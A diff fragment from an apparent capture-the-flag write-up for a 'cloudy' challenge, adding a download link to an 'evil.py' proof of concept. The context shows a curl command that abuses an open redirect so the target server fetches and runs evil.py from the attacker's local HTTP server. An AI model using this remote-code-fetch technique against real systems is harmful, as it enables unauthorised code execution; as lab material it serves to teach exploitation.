@@ -73,6 +73,8 @@ PYEOF
 $ python3 -m http.server 8892
 ```
 
+<strong>Download:</strong> [evil.py](https://raw.githubusercontent.com/1nt1m4cy/CTFs/main/Nestcon/poc/cloudy/evil.py)
+
 ```bash
 $ curl -sk -b c.txt -X POST "http://10.10.100.6:27025/run" \
     -d "file=/logout?redirect=http://10.10.0.186:8892/evil.py"
